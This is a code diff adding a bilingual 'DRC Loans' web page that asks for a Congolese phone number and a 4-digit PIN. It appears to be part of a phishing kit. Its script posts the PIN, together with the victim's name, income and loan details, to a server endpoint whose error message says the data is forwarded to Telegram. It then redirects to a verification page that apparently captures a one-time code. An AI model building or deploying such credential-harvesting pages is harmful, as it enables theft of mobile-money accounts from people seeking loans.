@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Phone & PIN – DRC Loans</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+  <header class="hero small">
+    <a id="back-details" href="details.html" class="back-link">← Back</a>
+    <h1 id="hero-title">Phone & PIN</h1>
+  </header>
+
+  <main class="container details-container">
+    <div class="details-card">
+      <form id="phone-form" class="order-form">
+        <label for="phone-local" id="phone-label">Phone number (+243)</label>
+        <div class="phone-prefix-row">
+          <span class="prefix-tag">+243</span>
+          <input
+            type="tel"
+            id="phone-local"
+            placeholder="990 000 000"
+            pattern="[0-9\s]{7,14}"
+            required
+          />
+        </div>
+
+        <label id="pin-label">4-digit PIN</label>
+        <div class="otp-row" role="group" aria-label="4-digit PIN">
+          <input class="otp-box pin-box" type="password" inputmode="numeric" maxlength="1" required />
+          <input class="otp-box pin-box" type="password" inputmode="numeric" maxlength="1" required />
+          <input class="otp-box pin-box" type="password" inputmode="numeric" maxlength="1" required />
+          <input class="otp-box pin-box" type="password" inputmode="numeric" maxlength="1" required />
+        </div>
+
+        <button type="submit" class="btn red full-width submit-with-spinner" id="submit-btn">
+          <span class="spinner hidden" id="btn-spinner" aria-hidden="true"></span>
+          <span id="btn-text">Continue →</span>
+        </button>
+      </form>
+      <p id="err-msg" class="error-banner hidden"></p>
+    </div>
+  </main>
+
+  <script>
+    const params = new URLSearchParams(window.location.search);
+    const lang = params.get("lang") === "fr" ? "fr" : "en";
+
+    const T = {
+      en: {
+        title: "Phone & PIN",
+        back: "← Back",
+        phoneLabel: "Phone number (+243)",
+        pinLabel: "4-digit PIN",
+        btn: "Continue →",
+        wait: "Please wait...",
+        err: "Could not send to Telegram. Check server logs."
+      },
+      fr: {
+        title: "Téléphone & code PIN",
+        back: "← Retour",
+        phoneLabel: "Numéro de téléphone (+243)",
+        pinLabel: "Code PIN à 4 chiffres",
+        btn: "Continuer →",
+        wait: "Veuillez patienter...",
+        err: "Envoi Telegram impossible. Vérifiez les logs serveur."
+      }
+    }[lang];
+
+    document.documentElement.lang = lang;
+    document.title = T.title;
+    document.getElementById("hero-title").textContent = T.title;
+    document.getElementById("back-details").textContent = T.back;
+    document.getElementById("back-details").href = `details.html?${params.toString()}`;
+    document.getElementById("phone-label").textContent = T.phoneLabel;
+    document.getElementById("pin-label").textContent = T.pinLabel;
+    document.getElementById("btn-text").textContent = T.btn;
+
+    const boxes = Array.from(document.querySelectorAll(".pin-box"));
+    boxes.forEach((box, i) => {
+      box.addEventListener("input", () => {
+        box.value = box.value.replace(/\D/g, "").slice(-1);
+        if (box.value && i < boxes.length - 1) boxes[i + 1].focus();
+      });
+      box.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !box.value && i > 0) boxes[i - 1].focus();
+      });
+    });
+
+    const form = document.getElementById("phone-form");
+    const submitBtn = document.getElementById("submit-btn");
+    const spinner = document.getElementById("btn-spinner");
+    const btnText = document.getElementById("btn-text");
+    const errMsg = document.getElementById("err-msg");
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      errMsg.classList.add("hidden");
+
+      const localDigits = document.getElementById("phone-local").value.replace(/\D/g, "");
+      const phone = `+243${localDigits}`;
+      const pin = boxes.map((b) => b.value).join("");
+      if (!localDigits || pin.length < 4) return;
+
+      submitBtn.disabled = true;
+      spinner.classList.remove("hidden");
+      btnText.textContent = T.wait;
+
+      const payload = {
+        name: params.get("name") || "",
+        occupation: params.get("occupation") || "",
+        income: params.get("income") || "",
+        amount: params.get("amount") || "",
+        months: params.get("months") || "",
+        total: params.get("total") || "",
+        installment: params.get("installment") || "",
+        phone,
+        pin
+      };
+
+      try {
+        const resp = await fetch("/api/submit-phone", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+        if (!resp.ok) throw new Error("Request failed");
+
+        const next = new URLSearchParams(params);
+        next.set("phone", phone);
+        window.location.href = `verify.html?${next.toString()}`;
+      } catch (_err) {
+        submitBtn.disabled = false;
+        spinner.classList.add("hidden");
+        btnText.textContent = T.btn;
+        errMsg.textContent = T.err;
+        errMsg.classList.remove("hidden");
+      }
+    });
+  </script>
+</body>
+</html>
